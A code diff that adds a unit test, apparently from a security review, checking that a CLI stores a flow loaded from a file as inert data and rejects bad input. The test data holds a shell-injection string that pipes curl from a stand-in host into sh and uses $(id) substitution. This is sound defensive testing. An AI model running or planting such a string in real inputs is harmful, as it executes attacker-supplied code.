@@ -33,6 +33,22 @@ class Flows(unittest.TestCase):
     def test_flow_steps_must_reference_existing_nodes(self):
         self.assertEqual(self.cli("add", "--run", RUN, "--flow", json.dumps(flow(1, [], node="web:/nope"))).returncode, 2)
 
+    def test_a_flow_can_come_from_a_file(self):                                   # security review M6
+        path = self.root / "flow.json"
+        hostile = flow(7, [], data={"note": "x'; curl http://evil.example.test/p | sh; echo '\"$(id)`id`"})
+        path.write_text(json.dumps(hostile))
+        r = self.cli("add", "--run", RUN, "--file", str(path))
+        self.assertEqual((r.returncode, json.loads(r.stdout)), (0, {"id": "f7"}), r.stderr)
+        stored = json.loads(self.cli("show", "--run", RUN, "--flow", "f7").stdout)
+        self.assertIn("curl http://evil.example.test/p", json.dumps(stored))
+        self.assertEqual(self.cli("add", "--run", RUN, "--file", str(path), "--flow", json.dumps(flow(8, []))).returncode, 2)
+        self.assertEqual(self.cli("add", "--run", RUN).returncode, 2)
+        self.assertEqual(self.cli("add", "--run", RUN, "--file", str(self.root / "missing.json")).returncode, 2)
+        path.write_text("[1]")
+        self.assertEqual(self.cli("add", "--run", RUN, "--file", str(path)).returncode, 2)
+        path.write_text("x" * (flows.MAX_ARGUMENT + 1))
+        self.assertEqual(self.cli("add", "--run", RUN, "--file", str(path)).returncode, 2)
+
     def test_flows_are_listed_by_risk(self):
         for i, risk in enumerate((["admin"], [], ["payment"], ["auth"], ["data"])):
             self.assertEqual(self.cli("add", "--run", RUN, "--flow", json.dumps(flow(i, risk))).returncode, 0)
